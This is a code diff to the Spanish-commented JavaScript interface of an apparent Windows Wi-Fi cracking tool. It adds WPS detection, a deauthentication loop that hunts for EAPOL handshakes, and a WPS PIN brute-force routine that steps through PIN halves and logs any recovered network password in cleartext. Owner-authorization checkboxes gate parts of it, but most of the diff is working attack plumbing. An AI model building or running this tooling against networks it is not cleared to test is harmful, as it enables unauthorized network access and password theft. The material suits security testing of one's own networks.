@@ -1066,7 +1066,7 @@ function rowsHtml(nets) {
   if (!nets.length) {
     return `
       <tr class="empty-row">
-        <td colspan="7">
+        <td colspan="8">
           <div class="empty-state">
             <span class="ei">&#128247;</span>
             <p>No se encontraron redes en este escaneo.</p>
@@ -1099,6 +1099,7 @@ function rowsHtml(nets) {
       <td class="td-num" style="color:${sigColor(n.signal)};text-align:right">${n.signal}%</td>
       <td class="td-num" style="color:var(--muted);text-align:right">${n.channel ?? '–'}</td>
       ${clientCountCell(n.bssid)}
+      ${wpsCell(n.bssid)}
       <td><span class="sec-badge"
                style="background:${secColor(n.security)}22;color:${secColor(n.security)};
                       border:1px solid ${secColor(n.security)}55;padding:3px 10px;
@@ -1134,6 +1135,33 @@ function clientCountCell(bssid) {
   return `<td class="td-num td-clients" style="text-align:right;color:${n ? 'var(--text)' : 'var(--muted)'}">`
     + `<span class="client-count" data-bssid="${esc(key)}" title="${escAttr(tip)}" `
     + `style="cursor:pointer;text-decoration:underline dotted">&#128101; ${n} ${noun}</span></td>`;
+}
+
+// Celda «WPS» de la tabla principal (detección pasiva, cont. 111): solo dato
+// real de la última captura pasiva (`_wpsInfo`: IE WPS parseado o AP visto sin
+// IE). «–» = no medido (nunca «sin WPS» inventado). El ataque WPS no tiene
+// ruta nativa en Windows (D-04); aquí solo se enseña lo detectado.
+function wpsCell(bssid) {
+  const key = String(bssid || '').toUpperCase();
+  const info = key ? (window._wpsInfo || {})[key] : null;
+  if (!info) {
+    return `<td class="td-num td-wps" style="text-align:right;color:var(--muted)" title="WPS sin medir en la última captura pasiva">–</td>`;
+  }
+  if (info.wps_known) {
+    const d = wpsDetail(info);
+    const ver = info.wps_version ? 'WPS ' + info.wps_version : 'WPS';
+    const estado = info.wps_locked
+      ? '<b style="color:var(--red)">LOCKED</b>'
+      : '<span style="color:var(--green)">abierta</span>';
+    const when = info.measuredAt ? ' · medido ' + new Date(info.measuredAt).toLocaleTimeString() : '';
+    const tip = escAttr(d.tip + when);
+    return `<td class="td-wps" style="text-align:right" title="${tip}">${esc(ver)} ${estado}</td>`;
+  }
+  if (info.wps_seen) {
+    const when = info.measuredAt ? ' · medido ' + new Date(info.measuredAt).toLocaleTimeString() : '';
+    return `<td class="td-wps" style="text-align:right;color:var(--muted)" title="AP visto en la captura pasiva sin IE WPS (medido)${escAttr(when)}">sin WPS</td>`;
+  }
+  return `<td class="td-num td-wps" style="text-align:right;color:var(--muted)" title="WPS sin medir en la última captura pasiva">–</td>`;
 }
 
 // Detalle (MACs) de una red medida. Se muestra en #clients-detail sin sacar al
@@ -2535,15 +2563,50 @@ window.scanAllClientCounts = async function (manual) {
     // WPS en la MISMA captura pasiva (ruta AIC: IE WPS de los beacons ya
     // capturados; sin segunda sesión WinUSB — cont. 70).
     const wpsList = (r && Array.isArray(r.wps)) ? r.wps : [];
+    const wpsSeen = (r && Array.isArray(r.wps_seen)) ? r.wps_seen : [];
+    // Poda al fusionar (cont. 111, espejo de clientes cont. 83): si ESTA
+    // captura pasiva produjo datos WPS, lo de escaneos anteriores de los
+    // BSSID escaneados que hoy no salieron se borra; si no, la columna
+    // mostraría un WPS viejo como si fuera de esta medición.
+    if (wpsList.length || wpsSeen.length) {
+      const freshWps = new Set();
+      wpsList.forEach(e => { const k = String(e.bssid || '').toUpperCase(); if (k) freshWps.add(k); });
+      wpsSeen.forEach(k0 => { const k = String(k0 || '').toUpperCase(); if (k) freshWps.add(k); });
+      window._wpsInfo = window._wpsInfo || Object.create(null);
+      scannedKeys.forEach(k => {
+        if (freshWps.has(k)) return;
+        delete window._wpsInfo[k];
+        const m = (lastNets || []).find(x => String(x.bssid || '').toUpperCase() === k);
+        if (m) {
+          delete m.wps_known; delete m.wps_version; delete m.wps_locked;
+          delete m.wps_config_methods; delete m.wps_password_id; delete m.wps_state; delete m.wps_seen;
+        }
+      });
+    }
     if (wpsList.length) {
       mergeWpsEntries(wpsList);
       const wok = wpsList.filter(e => e.wps_version && !e.wps_locked).length;
       log('[wps] ' + wpsList.length + ' router(s) con WPS en la misma captura pasiva (' + wok + ' abierta(s)).', 'ok');
+      // Detalle por red en el log (como clientes, cont. 80): primero las
+      // abiertas; máx. 15 + resumen. La columna WPS pinta el resto.
+      const sortedWps = [...wpsList].sort((a, b) => (a.wps_locked === b.wps_locked ? 0 : (a.wps_locked ? 1 : -1)));
+      let shownWps = 0;
+      sortedWps.forEach(e => {
+        if (shownWps >= 15) return;
+        const k = String(e.bssid || '').toUpperCase();
+        const net = (lastNets || []).find(x => String(x.bssid || '').toUpperCase() === k);
+        const label = net && net.ssid ? `${net.ssid} (${k})` : (e.essid ? `${e.essid} (${k})` : k);
+        const d = wpsDetail(e);
+        const bits = ['WPS ' + (e.wps_version || '?'), d.methods, d.state, e.wps_locked ? 'LOCKED' : 'abierta']
+          .filter(Boolean).join(' · ');
+        log(`[wps] ${label}: ${bits}`, e.wps_locked ? 'info' : 'ok');
+        shownWps++;
+      });
+      if (wpsList.length > shownWps) log('[wps] …y ' + (wpsList.length - shownWps) + ' red(es) más con WPS (ver columna).', 'info');
     } else if (r && r.route === 'aic') {
       log('[wps] sin IE WPS en la captura pasiva (no medido ≠ sin WPS).', 'info');
     }
     // Negativo medido: APs vistos sin IE WPS → «sin WPS» (no «–»).
-    const wpsSeen = (r && Array.isArray(r.wps_seen)) ? r.wps_seen : [];
     let sinWps = 0;
     wpsSeen.forEach(k0 => {
       const k = String(k0 || '').toUpperCase();
@@ -2595,12 +2658,12 @@ window.scanClientsNow = function () { return window.scanAllClientCounts(true); }
 // En modo automático se mide a clientsScan.secondsPerFreq por canal (config,
 // cont. 84: misma sensibilidad que la manual). El estado
 // se indica en #clients-scan-status junto al checkbox.
-// 1.0.119: el presupuesto (canales × segundos) sale de get_lab_config, no de
+// 1.0.119: el presupuesto (canales × segundos) sale de get_app_config, no de
 // números mágicos en el mensaje (la config subió a 20 canales × 6 s).
 async function clientsScanBudgetText() {
   try {
-    if (!window._labConfig) window._labConfig = await window.__invoke('get_lab_config');
-    const cs = (window._labConfig && window._labConfig.clientsScan) || {};
+    if (!window._appConfig) window._appConfig = await window.__invoke('get_app_config');
+    const cs = (window._appConfig && window._appConfig.clientsScan) || {};
     const secs = parseInt(cs.secondsPerFreq, 10) || 4;
     const maxF = parseInt(cs.maxFreqs, 10) || 8;
     const mins = Math.max(1, Math.round((secs * maxF) / 60));
@@ -4650,6 +4713,15 @@ window.simpleAttack = async function () {
   // B3: un ataque manual rearma el crack delegado aunque antes se pulsara
   // «Detener» (ese flag frena al cazador, no al botón Atacar).
   window._aicCancelRequested = false;
+  // Cont. 111 (log 20:49:54): un Atacar NUEVO también rearma `_simpleStop`.
+  // Sin esto, el flag que dejó un Detener anterior hacía salir al instante
+  // de los bucles de espera de abajo («Ataque detenido por el usuario durante
+  // la espera») aunque acabaras de pulsar Atacar contra otra red; lo
+  // reseteaba recién en la línea del try, después de esas esperas. Si el
+  // usuario pulsa Detener DURANTE la espera, el flag vuelve a ponerse y la
+  // espera aborta igual.
+  window._simpleStop = false;
+  window._autoStop = false;
   // La medición automática pendiente no se cancela aquí: su timer se
   // pospone solo mientras haya un ataque en curso (cont. 76).
   // NOTA: aquí había `if (!activeNet && ...)` con `activeNet` SIN DECLARAR en
@@ -4942,7 +5014,20 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
               if (window._simpleStop) break;
               if (vi > 0) log('[AIC] reintento variado ' + (vi + 1) + '/' + aicVariants.length + ' (count=' + (aicVariants[vi].count || 8) + ', observe=' + (aicVariants[vi].observeSecs || 12) + 's, scan=' + (aicVariants[vi].scanSecs || 8) + 's)…', 'warn');
               r = await window.runAicHandshake(Object.assign({ bssid, ssid, channel: ch, forceFresh: vi > 0 }, aicVariants[vi]));
-              if (r && r.success) break;
+              // Cont. 111: los intentos manuales sin efecto cuentan para el
+              // MISMO tope de 3 que para el cazador (1.0.105). Antes el
+              // manual gastaba sus 3 variantes y el `finally` lanzaba el
+              // cazador con el contador a 0, que repetía otras 3 tandas
+              // idénticas (~12 min) antes de parar.
+              if (r && r.success) {
+                window._aicNoEffectStreak = 0;
+                break;
+              }
+              if (r && /sin efecto observado/i.test(String(r.message || ''))) {
+                window._aicNoEffectStreak = (parseInt(window._aicNoEffectStreak, 10) || 0) + 1;
+              } else if (r) {
+                window._aicNoEffectStreak = 0;
+              }
               if (r && /Ataque bloqueado|sin BSSID válido/i.test(String(r.message || ''))) break;
             }
             // Solo heredar el .22000 si hay material real (success + no vacio).
@@ -5172,9 +5257,20 @@ const cap = await window.__invoke('native_capture', { ifaceGuid: natGuid, durati
     await restoreRadioAfterAttack();
     // Auto-caza EAPOL: tras el ataque (si no se capturó clave), sigue en bucle
     // DESAUTENTICANDO y buscando EAPOL hasta que el usuario pulse Detener.
-    if (!cracked && !stopped) {
+    // Cont. 111: si el propio ataque manual ya juntó 3 intentos seguidos con
+    // deauth sin efecto (reassoc=0), el cazador NO se lanza ni se reanuda:
+    // repetiría las mismas variantes contra el mismo diagnóstico inútil
+    // (tope 1.0.105). El contador se conserva; un Atacar posterior lo
+    // resetea si logra material o falla por otro motivo.
+    const noEffectCap = !cracked && !stopped && (parseInt(window._aicNoEffectStreak, 10) || 0) >= 3;
+    if (!cracked && !stopped && !noEffectCap) {
       const started = await window.maybeStartAutoHunt(bssid, ssid, ch);
       if (started) log('[auto-caza] cazador en bucle: sigue intentando deauth + watcher EAPOL.', 'ok');
+    } else if (noEffectCap) {
+      log('[auto-caza] ' + window._aicNoEffectStreak + ' intentos seguidos con deauth sin efecto (reassoc=0): no se lanza el cazador en bucle sobre el mismo diagnóstico. Revisa PMF del cliente/AP, canal o banda; pulsa Atacar para reintentar manualmente.', 'warn');
+      window._hunterPaused = false;
+      window._hunterPausedAic = false;
+      try { clearScheduledResume(); } catch (e) { /* sin reanudación pendiente */ }
     } else resumeHunterIfPaused();
     log(cracked
         ? '✅ Ataque finalizado: clave encontrada (ver logs/.cracked).'
@@ -6346,13 +6442,16 @@ window.aicWpsProbe = async function () {
   }
   window._aicCancelRequested = false;
   set('Sonda WPS: un intento de PIN (M1→M4). Acepta UAC; la antena se restaura sola.');
-  log('[wps] sonda nativa 1 intento: ' + bssid + ' ' + freq + 'MHz PIN ' + pin.replace(/\d(?=\d{2})/g, '•'), 'warn');
+  log('[wps] sonda nativa 1 intento: ' + bssid + ' ' + freq + 'MHz PIN ' + pin.replace(/\d/g, '*'), 'warn');
   window._aicBusy = true;
   try {
     const r = await window.__invoke('aic_wps_probe', { bssid, freq, ssid, pin });
     const msg = (r && r.message) || 'sin mensaje';
     set(((r && r.success) ? '✅ ' : '⚠️ ') + msg);
     log('[wps] ' + msg, (r && r.success) ? 'ok' : 'warn');
+    if (r && r.credential && r.credential.psk) {
+      log('[wps] credencial M8: SSID=' + r.credential.ssid + ' PSK=' + r.credential.psk, 'ok');
+    }
     if (r && r.output) log(r.output, 'output');
     return !!(r && r.success);
   } catch (e) {
@@ -6364,6 +6463,96 @@ window.aicWpsProbe = async function () {
     window._aicLastCaptureEnd = Date.now();
   }
 };
+// E0-46 F4: bucle WPS PIN por mitades (P1 0000-9999 / P2 000-999). Reutiliza
+// el enlace asociado y recorre M1-M8 por PIN; limites en config/uifipill.json
+// (wps.pinDelayMs, wps.stepTimeoutMs, wps.maxAttempts). Exito SOLO con PSK real
+// parseada de M8; parada honesta ante lockout, tope, cancelacion o bloqueo de
+// asociacion. El PIN nunca se muestra en claro (el worker enmascara y la UI loguea ********).
+listen('wps-progress', (ev) => {
+  const p = (ev && ev.payload) || {};
+  const prog = $('aic-wps-progress');
+  if (prog && p.message) prog.textContent = p.message;
+  if (p.phase === 'attempt' && p.message) log('[wps] ' + p.message, 'info');
+});
+
+window.aicWpsPinLoop = async function () {
+  const out = $('aic-wps-result');
+  const set = (m) => { if (out) out.textContent = m; };
+  const prog = $('aic-wps-progress');
+  const setProg = (m) => { if (prog) prog.textContent = m; };
+  const stopBtn = $('aic-wps-stop');
+  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
+  const ssid = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
+  const freq = parseInt(($('aic-freq') || {}).value, 10) || window.channelToFreqMhz(selectedChannel()) || 0;
+  const own = !!($('aic-wps-own') || {}).checked;
+  const p1Raw = (((($('aic-wps-p1') || {}).value || '0') + '').trim()) || '0';
+  const p2Raw = (((($('aic-wps-p2') || {}).value || '0') + '').trim()) || '0';
+  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
+  if (!macRe.test(bssid)) { set('BSSID invalido.'); return false; }
+  if (!ssid) { set('SSID obligatorio (red oculta: escribelo).'); return false; }
+  if (!freq) { set('Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return false; }
+  if (!/^\d{1,4}$/.test(p1Raw) || parseInt(p1Raw, 10) > 9999) { set('P1 inicial invalido (0000-9999).'); return false; }
+  if (!/^\d{1,3}$/.test(p2Raw) || parseInt(p2Raw, 10) > 999) { set('P2 inicial invalido (000-999).'); return false; }
+  if (!own) { set('Marca la confirmacion de red propia/autorizada: el bucle transmite al AP.'); return false; }
+  if (window._aicBusy) { set('Captura AIC en curso; no se lanza otra en paralelo.'); return false; }
+  if (!(await window.ensureAttackTargetAuthorized({ bssid, ssid, freq, source: 'aicWpsPinLoop' }))) {
+    set('Objetivo sin BSSID valido.'); return false;
+  }
+  let cfgText = '';
+  try {
+    if (!window._appConfig) window._appConfig = await window.__invoke('get_app_config');
+    const wc = (window._appConfig && window._appConfig.wps) || {};
+    const maxA = wc.maxAttempts || 100, delay = wc.pinDelayMs != null ? wc.pinDelayMs : 200, step = wc.stepTimeoutMs || 15000;
+    cfgText = ' (config: tope ' + maxA + ' intentos, delay ' + delay + ' ms, timeout ' + step + ' ms/paso)';
+    const cfgEl = $('aic-wps-config');
+    if (cfgEl) cfgEl.textContent = 'Limites config/uifipill.json:' + cfgText;
+  } catch (e) { /* sin config: el backend aplica sus defaults */ }
+  const p1 = parseInt(p1Raw, 10), p2 = parseInt(p2Raw, 10);
+  setProg('Lanzando bucle WPS PIN desde P1 ' + String(p1).padStart(4, '0') + '/P2 ' + String(p2).padStart(3, '0') + cfgText + '; acepta UAC.');
+  log('[wps] bucle PIN por mitades: ' + bssid + ' ' + freq + 'MHz desde P1=' + p1 + ' P2=' + p2 + cfgText, 'warn');
+  window._aicBusy = true;
+  window._aicWpsLoopBusy = true;
+  if (stopBtn) stopBtn.disabled = false;
+  try {
+    const r = await window.__invoke('aic_wps_pin_loop', { bssid, freq, ssid, startP1: p1, startP2: p2 });
+    const msg = (r && r.message) || 'sin mensaje';
+    set(((r && r.success) ? 'OK: ' : 'Aviso: ') + msg);
+    setProg('Bucle WPS terminado (' + ((r && r.status) || '?') + ', intentos ' + ((r && r.attempts) || 0) + '/' + ((r && r.maxAttempts) || '?') + ').');
+    log('[wps] ' + msg, (r && r.success) ? 'ok' : 'warn');
+    if (r && r.credential && r.credential.psk) {
+      log('[wps] credencial M8: SSID=' + r.credential.ssid + ' PSK=' + r.credential.psk, 'ok');
+    }
+    if (r && r.output) log(r.output, 'output');
+    return !!(r && r.success);
+  } catch (e) {
+    set('Error: ' + e);
+    log('[wps] bucle: ' + e, 'error');
+    return false;
+  } finally {
+    window._aicBusy = false;
+    window._aicWpsLoopBusy = false;
+    if (stopBtn) stopBtn.disabled = true;
+    window._aicLastCaptureEnd = Date.now();
+  }
+};
+
+window.aicWpsCancel = async function () {
+  const prog = $('aic-wps-progress');
+  if (!window._aicWpsLoopBusy) {
+    if (prog) prog.textContent = 'No hay bucle WPS en curso.';
+    return false;
+  }
+  if (prog) prog.textContent = 'Cancelacion solicitada; esperando a que el worker cierre y restaure la antena...';
+  log('[wps] cancelacion solicitada por el usuario', 'warn');
+  try {
+    const ok = await window.__invoke('aic_wps_cancel');
+    return !!ok;
+  } catch (e) {
+    log('[wps] cancelar: ' + e, 'error');
+    return false;
+  }
+};
+
 window.aicMon = async function () {
   const out = $('aic-result');
   const set = (m) => { if (out) out.textContent = m; };
